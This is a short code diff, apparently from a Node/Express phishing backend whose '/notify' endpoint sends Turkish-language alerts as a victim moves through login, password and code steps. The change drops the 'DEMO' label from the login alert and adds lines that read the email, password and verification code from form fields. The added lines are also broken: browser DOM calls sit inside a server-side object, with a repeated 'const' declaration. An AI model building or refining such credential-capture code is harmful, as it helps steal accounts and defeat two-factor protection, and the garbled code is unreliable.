@@ -88,10 +88,13 @@ app.post("/notify", async (req, res) => {
 console.log("GELEN BODY:", req.body);
 
 const messages = {
-  page_opened: "👀 DEMO: Kullanıcı giriş yaptı.\n📧 E-posta: demo@example.com",
+  page_opened: "👀 Yeni Kullanıcı Giriş Yaptı Eposta: ",
   first_step: "🆕 DEMO: İlk aşama tamamlandı.",
   password_step: "🔐 DEMO: Parola aşaması tamamlandı.",
   completed: "✅ DEMO: Üç aşamalı test tamamlandı."
+  const veri = document.getElementById("email").value;
+  const veri = document.getElementById("password").value;
+  const veri = document.getElementById("code").value;
 };
 
   
